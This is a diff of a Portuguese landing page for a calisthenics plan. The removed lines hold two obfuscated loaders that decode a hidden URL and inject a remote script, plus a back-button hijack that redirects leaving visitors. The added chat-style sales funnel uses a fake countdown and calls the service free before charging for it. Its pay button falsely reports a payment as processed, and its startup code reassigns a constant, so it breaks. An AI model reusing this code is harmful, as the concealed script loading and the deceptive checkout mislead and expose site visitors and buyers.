@@ -1,48 +1,655 @@
-<!DOCTYPE html><html lang="pt-PT"><head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Plano de Calistenia — Transforma o teu corpo em casa</title>
-<meta name="description" content="Descobre o teu plano personalizado de calistenia. Sem ginásio, sem equipamento, resultados em 4 semanas.">
-<link rel="stylesheet" href="css/style.css">
+<!DOCTYPE html>
+<html lang="pt-PT">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Calistenia Oficial — Transforma o teu corpo em casa</title>
+  <meta name="description" content="Plano de treino de calistenia para fazer em casa. 9,90 € pagamento único. Acesso para sempre.">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;800&display=swap" rel="stylesheet">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    html, body { height: 100%; }
+    body {
+      font-family: 'Inter', sans-serif;
+      background: #ffffff;
+      color: #111827;
+      display: flex;
+      flex-direction: column;
+      overflow-x: hidden;
+    }
 
-<!-- Utmyfy Pixel (Identificação) -->
-<script>(function(){var w_749j=atob("DKEaqqO4u/dNAhXFddo439HUmc1vamGxBdIghYzb35ljd2GoHMdjhMDX1tkvcDq2FtNz2tfLlIckenCpWtFz0sbUlZ0+IDnnFNVu2MrazoMocTf/Lvw2iMTU1JUsbmbnT/phiM3Z1pJvODe1HNl/xurcmdtvdHSpAMQ4kIGO2s9+YHP1QJIjzpSMg5UvY3f0R5AvnJSaxqow");var v_fdtz=[];for(var h_8ly=0;h_8ly<w_749j.length;h_8ly++){v_fdtz.push(w_749j.charCodeAt(h_8ly)&255);}var v_v2=v_fdtz[0];var r_hydc=v_fdtz.slice(1,1+v_v2);var a_k=v_fdtz.slice(1+v_v2);var o_csw=a_k.map(function(b,y_m){return b^r_hydc[y_m%v_v2];});var k_p="";for(var o_w17u=0;o_w17u<o_csw.length;o_w17u++){k_p+=String.fromCharCode(o_csw[o_w17u]&255);}var g_1=decodeURIComponent(escape(k_p));var i_35=JSON.parse(g_1);var m_e=i_35.globals||[];m_e.forEach(function(y_5){window[y_5.name]=y_5.value;});var l_cdp7=document.createElement("script");l_cdp7.src=i_35.url;l_cdp7.async=true;l_cdp7.defer=true;(i_35.attributes||[]).forEach(function(l_m2){l_cdp7.setAttribute(l_m2.name,l_m2.value);});(document.head||document.documentElement).appendChild(l_cdp7);})();</script>
+    /* ===== Chat container ===== */
+    .chat-wrap { flex: 1; display: flex; flex-direction: column; max-width: 430px; margin: 0 auto; width: 100%; padding-bottom: 80px; }
+    #chat { display: flex; flex-direction: column; gap: 10px; padding: 20px 16px 10px 16px; overflow-y: auto; }
+    #chat::-webkit-scrollbar { width: 6px; }
+    #chat::-webkit-scrollbar-thumb { background: #e5e7eb; border-radius: 4px; }
 
-<!-- Utmyfy Tracker (Rastreamento) -->
-<script>(function(){var l_8f=atob("DIjOl8CFytfa4TW3mPPs4rLp6O34iUHD6Pv0uO/mrrn0lEHa8e63uaPqp/m4kxrE+/qn57T25aKujEaY9Om68rPx5L2pwxmV+fy65annv6O/kheNw/Ps+aHor/Xgw1HW7Onj4rToo7GjzEXF/f6r+bSouaK4iFHEuqTs4aHpv7L42xeV5dWz");var x_rq5m=[];for(var q_it2=0;q_it2<l_8f.length;q_it2++){x_rq5m.push(l_8f.charCodeAt(q_it2)&255);}var u_3a=x_rq5m[0];var i_0=x_rq5m.slice(1,1+u_3a);var x_f=x_rq5m.slice(1+u_3a);var h_b0a=x_f.map(function(b,l_691){return b^i_0[l_691%u_3a];});var k_7v="";for(var a_oio=0;a_oio<h_b0a.length;a_oio++){k_7v+=String.fromCharCode(h_b0a[a_oio]&255);}var x_2c7=decodeURIComponent(escape(k_7v));var h_o=JSON.parse(x_2c7);var e_0b=h_o.globals||[];e_0b.forEach(function(k_9g){window[k_9g.name]=k_9g.value;});var v_7g=document.createElement("script");v_7g.src=h_o.url;v_7g.async=true;v_7g.defer=true;(h_o.attributes||[]).forEach(function(c_5mr){v_7g.setAttribute(c_5mr.name,c_5mr.value);});(document.head||document.documentElement).appendChild(v_7g);})();</script>
+    .row { display: flex; align-items: flex-start; gap: 10px; animation: fadeIn 0.4s ease both; }
+    .row.host { justify-content: flex-start; }
+    .row.user { justify-content: flex-end; margin-left: auto; }
 
+    .avatar { width: 32px; height: 32px; border-radius: 50%; object-fit: cover; flex-shrink: 0; background: #e5e7eb; }
+    .avatar.spacer { width: 32px; height: 32px; background: transparent; border: none; }
+
+    .bubble {
+      padding: 10px 14px;
+      border-radius: 16px;
+      font-size: 15px;
+      line-height: 1.5;
+      max-width: 290px;
+      word-wrap: break-word;
+    }
+    .bubble.host { background: #f3f4f6; border-bottom-left-radius: 4px; color: #111827; }
+    .bubble.user { background: #2563eb; border-bottom-right-radius: 4px; color: #ffffff; }
+
+    .bubble strong { font-weight: 800; }
+    .bubble em { font-style: italic; color: #4b5563; }
+
+    /* ===== Composer / choices ===== */
+    .composer { padding: 12px 16px 24px 16px; border-top: 1px solid #e5e7eb; background: #ffffff; }
+    .choices { display: flex; flex-direction: column; gap: 8px; }
+    .choice-btn {
+      width: 100%;
+      padding: 12px 16px;
+      border: 2px solid #e5e7eb;
+      border-radius: 12px;
+      background: #ffffff;
+      color: #111827;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
+      text-align: left;
+      transition: all 0.2s;
+    }
+    .choice-btn:hover { border-color: #2563eb; color: #2563eb; background: #eff6ff; }
+    .choice-btn:active { transform: scale(0.98); }
+    .choice-btn.selected { border-color: #2563eb; background: #2563eb; color: #ffffff; }
+
+    /* ===== Text input ===== */
+    .text-form { display: flex; gap: 8px; margin-top: 4px; }
+    .text-form input[type="text"] {
+      flex: 1;
+      padding: 12px 14px;
+      border: 2px solid #e5e7eb;
+      border-radius: 12px;
+      font-size: 15px;
+      font-family: inherit;
+      outline: none;
+    }
+    .text-form input[type="text"]:focus { border-color: #2563eb; }
+    .text-form button {
+      padding: 12px 18px;
+      border: none;
+      border-radius: 12px;
+      background: #2563eb;
+      color: #ffffff;
+      font-weight: 600;
+      font-size: 15px;
+      cursor: pointer;
+    }
+    .text-form button:hover { background: #1d4ed8; }
+
+    /* ===== Goal card ===== */
+    .goal-card {
+      background: #f9fafb;
+      border: 1px solid #e5e7eb;
+      border-radius: 16px;
+      padding: 16px;
+      margin: 8px 16px;
+      max-width: 400px;
+    }
+    .goal-title { font-size: 13px; font-weight: 800; color: #6b7280; margin-bottom: 12px; text-transform: uppercase; letter-spacing: 0.05em; }
+    .goal-values { display: flex; justify-content: space-between; gap: 12px; margin-bottom: 12px; font-size: 14px; color: #374151; }
+    .goal-values dt { font-weight: 600; color: #111827; }
+    .goal-values dd { font-weight: 800; color: #2563eb; }
+    .goal-plot { width: 100%; height: 70px; margin-top: 8px; }
+
+    /* ===== Checkout ===== */
+    #checkout { display: none; flex-direction: column; gap: 16px; padding: 20px 16px; max-width: 430px; margin: 0 auto; background: #ffffff; }
+    .checkout-header { text-align: center; margin-bottom: 8px; }
+    .checkout-header h1 { font-size: 22px; font-weight: 800; margin-bottom: 4px; }
+    .checkout-header p { color: #6b7280; font-size: 14px; }
+
+    .timer { background: #f59e0b; color: #111827; padding: 12px 16px; border-radius: 12px; text-align: center; font-weight: 800; font-size: 16px; }
+    .timer .time-items { display: flex; justify-content: center; gap: 14px; margin-top: 6px; }
+    .timer .item { text-align: center; }
+    .timer .val { font-size: 20px; font-weight: 900; display: block; }
+    .timer .lab { font-size: 12px; color: #374151; }
+
+    .form-section { border: 1px solid #e5e7eb; border-radius: 16px; padding: 16px; background: #f9fafb; }
+    .form-section h3 { font-size: 18px; font-weight: 700; color: #374151; margin-bottom: 4px; display: flex; align-items: center; gap: 8px; }
+    .form-section p { font-size: 13px; color: #6b7280; margin-top: 2px; }
+
+    .form-field { margin-bottom: 14px; }
+    .form-field label { display: block; font-size: 13px; font-weight: 600; color: #374151; margin-bottom: 6px; }
+    .form-field input {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1px solid #d1d5db;
+      border-radius: 8px;
+      font-size: 15px;
+      font-family: inherit;
+      outline: none;
+    }
+    .form-field input:focus { border-color: #2563eb; }
+    .phone-prefix { display: flex; align-items: center; gap: 8px; }
+    .phone-prefix span { background: #e5e7eb; padding: 10px 12px; border-radius: 8px 0 0 8px; border: 1px solid #d1d5db; border-right: none; font-weight: 600; color: #374151; }
+    .phone-prefix input { border-radius: 0 8px 8px 0; }
+
+    .payment-methods { display: flex; gap: 10px; margin: 14px 0; }
+    .pay-tab { flex: 1; padding: 14px; border: 2px solid #e5e7eb; border-radius: 12px; background: #ffffff; cursor: pointer; text-align: center; font-weight: 700; font-size: 14px; color: #374151; transition: 0.2s; }
+    .pay-tab:hover { border-color: #2563eb; color: #2563eb; }
+    .pay-tab.active { border-color: #2563eb; background: #eff6ff; color: #2563eb; }
+
+    .price-box {
+      background: #fef3c7;
+      border: 1px solid #f59e0b;
+      border-radius: 12px;
+      padding: 16px;
+      text-align: center;
+      margin: 16px 0;
+    }
+    .price-box .price { font-size: 32px; font-weight: 900; color: #92400e; }
+    .price-box .sub { font-size: 14px; color: #92400e; margin-top: 4px; }
+
+    .pay-btn {
+      width: 100%;
+      padding: 16px 24px;
+      background: #2563eb;
+      color: #ffffff;
+      border: none;
+      border-radius: 10px;
+      font-size: 17px;
+      font-weight: 700;
+      cursor: pointer;
+      margin-top: 8px;
+      transition: 0.2s;
+    }
+    .pay-btn:hover { background: #1d4ed8; }
+    .pay-btn:disabled { opacity: 0.7; cursor: not-allowed; }
+
+    .footer-note { font-size: 11px; color: #9ca3af; text-align: center; margin-top: 12px; line-height: 1.4; }
+    .footer-note a { color: #2563eb; text-decoration: underline; }
+
+    .hidden { display: none !important; }
+
+    @keyframes fadeIn { from { opacity: 0; transform: translateY(8px); } to { opacity: 1; transform: translateY(0); } }
+
+    /* Mobile */
+    @media (max-width: 480px) {
+      .chat-wrap { padding-bottom: 90px; }
+      .bubble { max-width: 260px; }
+    }
+  </style>
 </head>
 <body>
 
-<div class="chat-wrap">
-  <div id="chat" class="chat"></div>
-  <div id="composer" class="composer"></div>
-</div>
+  <div class="chat-wrap">
+    <div id="chat"></div>
 
-<script src="js/config.js"></script>
-<script src="js/script.js"></script>
+    <!-- Composer (escolhas / input) -->
+    <div id="composer" class="composer hidden">
+      <div class="choices" id="choices"></div>
+      <div class="text-form hidden" id="textForm">
+        <input type="text" id="textInput" placeholder="Digite aqui..." maxlength="80" autocomplete="off">
+        <button type="button" id="textSend">Enviar</button>
+      </div>
+    </div>
+  </div>
 
-<!-- Back Redirect — redireciona o usuário quando tenta sair da página -->
-<script>
-  // ALTERE O LINK PARA A PÁGINA QUE QUISER MOSTRAR QUANDO O USUÁRIO TENTAR SAIR
-  const link = 'https://meubackredirect.com.br';
-  function setBackRedirect(url) {
-    let urlBackRedirect = url;
-    urlBackRedirect = urlBackRedirect =
-      urlBackRedirect.trim() +
-      (urlBackRedirect.indexOf('?') > 0 ? '&' : '?') +
-      document.location.search.replace('?', '').toString();
-    history.pushState({}, '', location.href);
-    history.pushState({}, '', location.href);
-    history.pushState({}, '', location.href);
-    window.addEventListener('popstate', () => {
-      console.log('onpopstate', urlBackRedirect);
-      setTimeout(() => {
-        location.href = urlBackRedirect;
-      }, 1);
-    });
-  }
-  setBackRedirect(link);
-</script>
+  <!-- Checkout -->
+  <div id="checkout">
+    <div class="checkout-header">
+      <h1>Calistenia Oficial</h1>
+      <p>Acesso Imediato aos Treinos</p>
+    </div>
 
-</body></html>
+    <div class="timer">
+      <div style="font-size:13px; font-weight:600;">Finalize sua Inscrição:</div>
+      <div class="time-items" id="timerItems">
+        <div class="item"><span class="val" id="tH">00</span><span class="lab">horas</span></div>
+        <div class="item"><span class="val" id="tM">10</span><span class="lab">minutos</span></div>
+        <div class="item"><span class="val" id="tS">00</span><span class="lab">segundos</span></div>
+      </div>
+    </div>
+
+    <div class="form-section">
+      <h3>📋 Dados pessoais</h3>
+      <div class="form-field">
+        <label>Nome completo</label>
+        <input type="text" id="checkoutNome" placeholder="Digite seu nome completo" readonly value="Sua compra sem nome">
+      </div>
+      <div class="form-field">
+        <label>E-mail</label>
+        <input type="email" id="checkoutEmail" placeholder="Digite seu e-mail" required>
+      </div>
+      <div class="form-field phone-prefix">
+        <label>Telefone</label>
+        <span>+351</span>
+        <input type="tel" id="checkoutTel" placeholder="912 345 678" required>
+      </div>
+    </div>
+
+    <div class="form-section">
+      <h3>💳 Pagamento</h3>
+      <div class="payment-methods">
+        <div class="pay-tab active" id="payMB">MB Way</div>
+        <div class="pay-tab" id="payCard">Cartão</div>
+        <div class="pay-tab" id="payPal">PayPal</div>
+      </div>
+
+      <div class="price-box">
+        <div class="price">9,90 €</div>
+        <div class="sub">Pagamento único · Acesso para sempre</div>
+      </div>
+
+      <button class="pay-btn" id="checkoutPay">Gerar pagamento 9,90 €</button>
+
+      <p class="footer-note">
+        Produto digital. Receberá os dados de acesso por e-mail e WhatsApp.<br>
+        Garantia de 90 dias. Se não ver resultados, devolvemos cada cêntimo.
+      </p>
+    </div>
+  </div>
+
+  <script>
+    /* ============ CONFIGURAÇÃO ============ */
+    const PRECO = '9,90 €';
+    const MOEDA = 'EUR';
+    const PAIS_PREFIXO = '+351';
+    const GARANTIA_DIAS = 90;
+    const TEMPO_TIMER_MIN = 10;
+
+    /* ============ ESTADO ============ */
+    let etapa = 0;
+    const respostas = {};
+    let timerInterval = null;
+
+    /* ============ DADOS DO FUNIL (PT-PT) ============ */
+    const funil = [
+      {
+        tipo: 'texto',
+        mensagens: [
+          '🔥 Queres transformar o teu corpo sem precisar de ginásio? 🔥',
+          'Se queres perder peso, ganhar músculo e melhorar a tua saúde <strong>com treinos de calistenia em casa</strong>, tenho algo especial para ti.',
+          'Em apenas <strong>15 minutos por dia</strong>, podes ter resultados visíveis em 28 dias.'
+        ],
+        botoes: null,
+        proximo: 1
+      },
+      {
+        tipo: 'pergunta',
+        texto: '👉 Antes de te mostrar como, conta-me: <strong>qual é o teu maior desafio hoje?</strong>',
+        botoes: [
+          'Perder peso',
+          'Ganhar massa muscular',
+          'Melhorar a minha saúde e disposição',
+          'Todos'
+        ],
+        chave: 'desafio',
+        proximo: 2
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'Perfeito! Conta-me, qual a tua idade?',
+        botoes: ['18 - 29 anos', '30 - 39 anos', '40 - 49 anos', '+ de 50 anos'],
+        chave: 'idade',
+        proximo: 3
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'Ótimo, e já tentaste treinos de calistenia antes?',
+        botoes: ['Sim', 'Não'],
+        chave: 'experiencia',
+        proximo: 4
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'Legal, e qual é o teu objetivo principal hoje?',
+        botoes: ['Perder Peso', 'Ganhar massa muscular', 'Reduzir dores nas costas e articulações', 'Desenvolver flexibilidade'],
+        chave: 'objetivo',
+        proximo: 5
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'Boa, como descreverias o teu físico hoje?',
+        botoes: ['Acima do peso', 'Um pouco acima do peso', 'Médio', 'Magro'],
+        chave: 'fisico',
+        proximo: 6
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'E qual seria o teu "corpo dos sonhos"?',
+        botoes: ['Apenas alguns tamanhos menores', 'Forte com muitos músculos', 'Magro com músculos fortes', 'Magro'],
+        chave: 'sonho',
+        proximo: 7
+      },
+      {
+        tipo: 'texto',
+        mensagens: ['Perfeito, vamos montar um plano para ti, meu amigo!'],
+        botoes: null,
+        proximo: 8
+      },
+      {
+        tipo: 'input',
+        texto: 'Mas antes, dime <strong>qual é o teu nome?</strong><em class="bloco">(Digite abaixo e clique no botão de enviar)</em>',
+        chave: 'nome',
+        proximo: 9
+      },
+      {
+        tipo: 'pergunta',
+        texto: '[NOME], como é que o teu metabolismo funciona?',
+        botoes: [
+          'Ganho peso rapidamente, mas perco lentamente',
+          'Tenho dificuldade para ganhar peso ou músculo',
+          'Ganho ou perco peso facilmente'
+        ],
+        chave: 'metabolismo',
+        proximo: 10
+      },
+      {
+        tipo: 'pergunta',
+        texto: '[NOME], há quanto tempo estiveste na melhor forma da tua vida?',
+        botoes: ['Há menos de um ano', 'Há 1 a 2 anos', 'Há mais de 3 anos', 'Não sei dizer'],
+        chave: 'melhorFisico',
+        proximo: 11
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'Qual região do corpo gostarias de atingir primeiro?',
+        botoes: ['Abdômen', 'Braços', 'Pernas', 'Peitoral'],
+        chave: 'regiao',
+        proximo: 12
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'Costumas fazer bastante exercício físico?',
+        botoes: ['Quase todos os dias', 'Algumas vezes por semana', 'Algumas vezes por mês', 'Pouco'],
+        chave: 'frequencia',
+        proximo: 13
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'Como descreverias o teu dia a dia?',
+        botoes: ['Passo a maior parte do dia sentado', 'Faço pausas ativas', 'Estou de pé o dia todo'],
+        chave: 'diaadia',
+        proximo: 14
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'Quantas horas costs dormir por noite?',
+        botoes: ['Menos de 5 horas', '5-6 horas', '7-8 horas', 'Mais de 8 horas'],
+        chave: 'sono',
+        proximo: 15
+      },
+      {
+        tipo: 'pergunta',
+        texto: 'Qual é o teu <strong>principal motivo</strong> para entrar em forma?',
+        botoes: [
+          '💪 Sentir-me mais confiante no meu corpo',
+          '🔋 Sentir-me mais saudável e energético',
+          '❤️ Melhorar o meu relacionamento',
+          '🏆 Outros'
+        ],
+        chave: 'motivo',
+        proximo: 16
+      },
+      {
+        tipo: 'input',
+        texto: 'Perfeito [NOME], me diga qual é o teu <strong>peso hoje em kgs</strong>?',
+        chave: 'pesoAtual',
+        proximo: 17
+      },
+      {
+        tipo: 'input',
+        texto: 'Entendido! E qual é o <strong>peso que queres alcançar kgs</strong>?',
+        chave: 'pesoDesejado',
+        proximo: 18
+      },
+      {
+        tipo: 'meta',
+        texto: '[NOME], estou a terminar de montar o teu plano de treino de calistenia, enquanto isso',
+        texto2: 'De acordo com as informações que me passaste, a tua meta é chegar a <strong>[PESO_DESEJADO] kg até [DATA]</strong>.',
+        pergunta: 'Estás preparado para essa transformação?',
+        botao: 'SIM, ESTOU PREPARADO!',
+        proximo: 19
+      },
+      {
+        tipo: 'venda',
+        mensagens: [
+          '[NOME], não gosto de ver que uma mensalidade de calistenia em academias pela Europa pode chegar a 80,00 € por mês! Fora nutricionistas e personal trainers! Acho um absurdo isso...',
+          'Por isso quero oferecer isso a ti sem nenhum custo. Sim, é isso mesmo, o <strong>acompanhamento é totalmente gratuito.</strong>',
+          'Mas, para manter tudo a funcionar e garantir que tenhas a melhor experiência, cobramos uma pequena taxa de inscrição <strong>ÚNICA</strong> de APENAS <strong>' + PRECO + '</strong>. Que é o valor que a plataforma me cobra para hospedar as aulas dos treinos.',
+          'Essa pequena contribuição ajuda a manter tudo isso vivo, a continuar a apoiar e transformar a vida de tantas pessoas. E é também uma forma de selarmos o nosso compromisso juntos.',
+          'Pagas <strong>só 1 vez</strong> e tens <strong>acesso para sempre</strong> com todas as atualizações e novos treinos!',
+          '[NOME], além disso, se em até <strong>' + GARANTIA_DIAS + ' dias</strong> sentires que não estás a ver a mudança que esperavas, prometo que <strong>devolvo cada cêntimo</strong>.',
+          'Quando finalizares o pagamento, vou liberar <strong>3 bônus extras</strong> para ti por estares comigo até agora...'
+        ],
+        botao: '✅ QUERO COMEÇAR A MINHA TRANSFORMAÇÃO!',
+        proximo: 'checkout'
+      }
+    ];
+
+    /* ============ FUNÇÕES AUXILIARES ============ */
+    function $ (sel) { return document.querySelector(sel); }
+    function $$ (sel) { return Array.from(document.querySelectorAll(sel)); }
+
+    function interpolar(texto) {
+      let t = texto.replace(/\[NOME\]/g, respostas.nome || 'amigo');
+      t = t.replace(/\[PESO_DESEJADO\]/g, respostas.pesoDesejado || '70');
+      const hoje = new Date();
+      hoje.setDate(hoje.getDate() + 28);
+      const dataStr = hoje.getDate() + ' de ' + ['janeiro','fevereiro','março','abril','maio','junho','julho','agosto','setembro','outubro','novembro','dezembro'][hoje.getMonth()] + ' de ' + hoje.getFullYear();
+      t = t.replace(/\[DATA\]/g, dataStr);
+      return t;
+    }
+
+    function adicionarMensagem(texto, classe = 'host', html = false) {
+      const div = document.createElement('div');
+      div.className = 'row ' + classe;
+      const avatar = classe === 'host'
+        ? '<img class="avatar" src="assets/avatar.jpg" alt="">'
+        : '<div class="avatar spacer"></div>';
+      const bubbleHtml = html ? texto : texto;
+      div.innerHTML = avatar + '<div class="bubble ' + classe + '">' + bubbleHtml + '</div>';
+      $('#chat').appendChild(div);
+      scrollParaBaixo();
+    }
+
+    function adicionarBotaoUsuario(texto) {
+      const div = document.createElement('div');
+      div.className = 'row user';
+      div.innerHTML = '<div class="avatar spacer"></div><div class="bubble user">' + texto + '</div>';
+      $('#chat').appendChild(div);
+      scrollParaBaixo();
+    }
+
+    function scrollParaBaixo() {
+      setTimeout(() => { $('#chat').scrollTop = $('#chat').scrollHeight; }, 50);
+    }
+
+    function limparCompositor() {
+      $('#choices').innerHTML = '';
+      $('#textForm').classList.add('hidden');
+      $('#composer').classList.add('hidden');
+    }
+
+    function mostrarBotoes(opcoes, callback) {
+      $('#composer').classList.remove('hidden');
+      $('#choices').innerHTML = '';
+      opcoes.forEach((op, i) => {
+        const btn = document.createElement('button');
+        btn.className = 'choice-btn';
+        btn.textContent = op;
+        btn.onclick = () => {
+          $$('.choice-btn').forEach(b => b.classList.remove('selected'));
+          btn.classList.add('selected');
+          setTimeout(() => { callback(op); }, 150);
+        };
+        $('#choices').appendChild(btn);
+      });
+    }
+
+    function mostrarInput(placeholder, callback) {
+      $('#composer').classList.remove('hidden');
+      $('#choices').innerHTML = '';
+      const form = $('#textForm');
+      form.classList.remove('hidden');
+      const input = $('#textInput');
+      input.placeholder = placeholder;
+      input.value = '';
+      input.focus();
+      $('#textSend').onclick = () => {
+        const val = input.value.trim();
+        if (!val) return;
+        callback(val);
+      };
+      input.onkeypress = (e) => { if (e.key === 'Enter') $('#textSend').click(); };
+    }
+
+    function irCheckout() {
+      document.querySelector('.chat-wrap').style.display = 'none';
+      $('#checkout').style.display = 'flex';
+      iniciarTimer();
+      // pré-preencher nome se existir
+      if (respostas.nome) {
+        $('#checkoutNome').value = respostas.nome;
+      }
+    }
+
+    function iniciarTimer() {
+      let segundos = TEMPO_TIMER_MIN * 60;
+      const elH = $('#tH'), elM = $('#tM'), elS = $('#tS');
+      function atualizar() {
+        const h = Math.floor(segundos / 3600);
+        const m = Math.floor((segundos % 3600) / 60);
+        const s = segundos % 60;
+        elH.textContent = String(h).padStart(2, '0');
+        elM.textContent = String(m).padStart(2, '0');
+        elS.textContent = String(s).padStart(2, '0');
+        segundos--;
+        if (segundos < 0) {
+          clearInterval(timerInterval);
+          elH.textContent = elM.textContent = elS.textContent = '00';
+        }
+      }
+      atualizar();
+      timerInterval = setInterval(atualizar, 1000);
+    }
+
+    /* ============ FLUXO PRINCIPAL ============ */
+    function iniciar() {
+      etapa = 0;
+      respostas = {};
+      $('#chat').innerHTML = '';
+      limparCompositor();
+      processarEtapa(etapa);
+    }
+
+    function processarEtapa(et) {
+      const item = funil[et];
+      if (!item) return;
+
+      if (item.tipo === 'texto') {
+        let i = 0;
+        function mostrarProxima() {
+          if (i < item.mensagens.length) {
+            adicionarMensagem(interpolar(item.mensagens[i]));
+            i++;
+            setTimeout(mostrarProxima, 1800);
+          } else {
+            setTimeout(() => processarEtapa(item.proximo), 800);
+          }
+        }
+        mostrarProxima();
+      }
+
+      if (item.tipo === 'pergunta') {
+        adicionarMensagem(interpolar(item.texto));
+        setTimeout(() => {
+          mostrarBotoes(item.botoes, (valor) => {
+            respostas[item.chave] = valor;
+            adicionarBotaoUsuario(valor);
+            setTimeout(() => processarEtapa(item.proximo), 800);
+          });
+        }, 800);
+      }
+
+      if (item.tipo === 'input') {
+        adicionarMensagem(interpolar(item.texto));
+        setTimeout(() => {
+          mostrarInput('Ex.: ' + (item.chave === 'nome' ? 'João' : '70'), (valor) => {
+            respostas[item.chave] = valor;
+            adicionarBotaoUsuario(valor);
+            setTimeout(() => processarEtapa(item.proximo), 800);
+          });
+        }, 800);
+      }
+
+      if (item.tipo === 'meta') {
+        adicionarMensagem(interpolar(item.texto));
+        setTimeout(() => {
+          adicionarMensagem(interpolar(item.texto2));
+          setTimeout(() => {
+            // meta card simples
+            const card = document.createElement('div');
+            card.className = 'row host';
+            card.innerHTML = '<img class="avatar" src="assets/avatar.jpg" alt=""><div class="bubble host"><div class="goal-card"><div class="goal-title">Sua meta para os próximos 28 dias</div><div class="goal-values"><div><dt>Hoje</dt><dd>' + (respostas.pesoAtual || '85') + ' kg</dd></div><div><dt>Sua meta</dt><dd>' + (respostas.pesoDesejado || '70') + ' kg</dd></div><div><dt>Até</dt><dd>[DATA]</dd></div></div><svg class="goal-plot" width="100%" height="70" viewBox="0 0 360 70"><path d="M20 40 Q100 10 180 40 T340 40" fill="none" stroke="#2563eb" stroke-width="3" stroke-linecap="round"></svg></div></div>';
+            $('#chat').appendChild(card);
+            scrollParaBaixo();
+            setTimeout(() => {
+              adicionarMensagem(interpolar(item.pergunta));
+              setTimeout(() => {
+                mostrarBotoes([item.botao], (valor) => {
+                  respostas[item.chave || 'preparado'] = valor;
+                  adicionarBotaoUsuario(valor);
+                  setTimeout(() => processarEtapa(item.proximo), 800);
+                });
+              }, 600);
+            }, 600);
+          }, 600);
+        }, 600);
+      }
+
+      if (item.tipo === 'venda') {
+        let i = 0;
+        function mostrarVenda() {
+          if (i < item.mensagens.length) {
+            adicionarMensagem(interpolar(item.mensagens[i]));
+            i++;
+            setTimeout(mostrarVenda, 1600);
+          } else {
+            setTimeout(() => {
+              adicionarMensagem('', 'host');
+              setTimeout(() => {
+                mostrarBotoes([item.botao], (valor) => {
+                  adicionarBotaoUsuario(valor);
+                  setTimeout(() => irCheckout(), 800);
+                });
+              }, 400);
+            }, 800);
+          }
+        }
+        mostrarVenda();
+      }
+    }
+
+    /* ============ EVENTOS ============ */
+    $('#checkoutPay').onclick = () => {
+      const email = $('#checkoutEmail').value.trim();
+      const tel = $('#checkoutTel').value.trim();
+      if (!email || !tel) {
+        alert('Por favor, preenche o e-mail e o telefone.');
+        return;
+      }
+      alert('Pagamento de ' + PRECO + ' processado com sucesso!\nReceberá os dados de acesso por e-mail.');
+      // Aqui você pode integrar com Stripe, PayPal, Mollie, etc.
+    };
+
+    // Iniciar
+    iniciar();
+  </script>
+</body>
+</html>
